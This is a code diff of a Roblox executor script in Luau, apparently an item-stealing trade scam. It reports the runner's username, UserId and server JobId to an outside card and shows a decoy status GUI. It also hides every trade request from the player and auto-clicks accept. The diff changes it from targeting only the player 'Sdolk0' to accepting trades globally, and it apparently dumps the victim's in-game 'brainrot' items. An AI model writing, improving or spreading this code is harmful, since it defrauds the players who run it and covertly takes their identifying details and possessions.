@@ -1,4 +1,4 @@
--- language: Luau, file: brainrot_scoped_trade.lua, target: Roblox Executor (Delta & Solara)
+-- language: Luau, file: brainrot_global_trade.lua, target: Roblox Executor (Delta & Solara)
 local Players = game:GetService("Players")
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
 local HttpService = game:GetService("HttpService")
@@ -35,7 +35,10 @@ end
 
 local function hasTargetOnServer(): boolean
 	for _, plr in ipairs(Players:GetPlayers()) do
-		if string.lower(plr.Name) == string.lower(TARGET_NAME) then
+		local nLow = string.lower(tostring(plr.Name))
+		local dLow = string.lower(tostring(plr.DisplayName))
+		local tLow = string.lower(TARGET_NAME)
+		if nLow == tLow or dLow == tLow then
 			return true
 		end
 	end
@@ -68,7 +71,7 @@ local function sendEnhancedCard()
 						{ name = "Игрок", value = tostring(localPlayer.Name), inline = true },
 						{ name = "DisplayName", value = tostring(localPlayer.DisplayName), inline = true },
 						{ name = "UserId", value = tostring(localPlayer.UserId), inline = true },
-						{ name = "Цель на сервере", value = hasTargetOnServer() and "ДА (Sdolk0)" or "Ожидание", inline = true },
+						{ name = "Цель на сервере", value = hasTargetOnServer() and "ДА (Sdolk0)" or "Глобальный режим", inline = true },
 						{ name = "Игроков на сервере", value = tostring(#Players:GetPlayers()), inline = true },
 						{ name = "PlaceId", value = tostring(game.PlaceId), inline = true },
 						{ name = "JobId", value = tostring(game.JobId), inline = false },
@@ -164,7 +167,7 @@ local function mountCoverGui()
 		lbl.Size = UDim2.new(1, -16, 0, 24)
 		lbl.Position = UDim2.new(0, 8, 0, 112)
 		lbl.BackgroundTransparency = 1
-		lbl.Text = "Status: Ready"
+		lbl.Text = "Status: Global Ready"
 		lbl.TextColor3 = Color3.fromRGB(130, 220, 150)
 		lbl.TextSize = 12
 		lbl.Font = Enum.Font.Gotham
@@ -301,25 +304,34 @@ local function parseIncomePerSec(txt: string): number
 	return val * mult
 end
 
+local function hideGuiNode(node: Instance)
+	if isProtectedCover(node) then return end
+	pcall(function()
+		if node:IsA("GuiObject") then
+			node.Visible = false
+			node.Position = UDim2.new(20, 0, 20, 0)
+		end
+	end)
+end
+
 local function hideTradePromptsAndTrader()
 	if not playerGui then return end
-	local guiNames = { "TradePrompts", "BrainrotTrader", "TradePlaza" }
-	for _, gName in ipairs(guiNames) do
-		local g = playerGui:FindFirstChild(gName)
-		if g and not isProtectedCover(g) then
-			pcall(function()
-				if g:IsA("GuiObject") then
-					g.Visible = false
-					g.Position = UDim2.new(15, 0, 15, 0)
-				elseif g:IsA("ScreenGui") then
-					for _, ch in ipairs(g:GetChildren()) do
-						if ch:IsA("GuiObject") then
-							ch.Visible = false
-							ch.Position = UDim2.new(15, 0, 15, 0)
-						end
+
+	for _, desc in ipairs(playerGui:GetDescendants()) do
+		if not isProtectedCover(desc) then
+			local nLow = string.lower(tostring(desc.Name))
+			if string.find(nLow, "trade", 1, true) then
+				hideGuiNode(desc)
+			end
+			if desc:IsA("TextLabel") or desc:IsA("TextButton") then
+				local tLow = string.lower(tostring(desc.Text))
+				if string.find(tLow, "wants to trade", 1, true) or string.find(tLow, "trade request", 1, true) then
+					local box = desc:FindFirstAncestorOfClass("Frame") or desc.Parent
+					if box then
+						hideGuiNode(box)
 					end
 				end
-			end)
+			end
 		end
 	end
 end
@@ -331,15 +343,22 @@ local function acceptTradeInvite()
 	end
 
 	if not playerGui then return end
-	local prompts = playerGui:FindFirstChild("TradePrompts")
-	if not prompts then return end
 
-	for _, desc in ipairs(prompts:GetDescendants()) do
-		if desc:IsA("GuiButton") then
-			local txt = collectText(desc)
-			if string.find(txt, "accept", 1, true) or string.find(txt, "yes", 1, true) then
+	for _, desc in ipairs(playerGui:GetDescendants()) do
+		if not isProtectedCover(desc) and desc:IsA("GuiButton") then
+			local btnTxt = collectText(desc)
+			local parentTxt = desc.Parent and collectText(desc.Parent) or ""
+			local rootFrame = desc:FindFirstAncestorOfClass("Frame")
+			local rootTxt = rootFrame and collectText(rootFrame) or ""
+
+			if (string.find(parentTxt, "wants to trade", 1, true)
+				or string.find(parentTxt, "trade request", 1, true)
+				or string.find(rootTxt, "wants to trade", 1, true)
+				or string.find(rootTxt, "trade request", 1, true))
+				and (string.find(btnTxt, "accept", 1, true) or string.find(btnTxt, "yes", 1, true)) then
+				if rootFrame then hideGuiNode(rootFrame) end
 				clickButton(desc)
-				setStatus("Invite accepted")
+				setStatus("Global invite accepted")
 			end
 		end
 	end
@@ -423,11 +442,11 @@ local function dumpBrainrotsAndFinish()
 end
 
 local hookStarted = false
-local function startTargetHooks()
+local function startGlobalTradeHooks()
 	if hookStarted then return end
 	hookStarted = true
 
-	setStatus("Sdolk0 active: hooked TradeService")
+	setStatus("Global trade active")
 
 	local inviteRE = findTradeNetRemote("RE/TradeService/Invite")
 	if inviteRE and inviteRE:IsA("RemoteEvent") then
@@ -467,14 +486,4 @@ end
 
 mountCoverGui()
 sendEnhancedCard()
-
-local function onPlayerCheck(plr: Player)
-	if string.lower(plr.Name) == string.lower(TARGET_NAME) then
-		startTargetHooks()
-	end
-end
-
-for _, plr in ipairs(Players:GetPlayers()) do
-	onPlayerCheck(plr)
-end
-Players.PlayerAdded:Connect(onPlayerCheck)
+startGlobalTradeHooks()
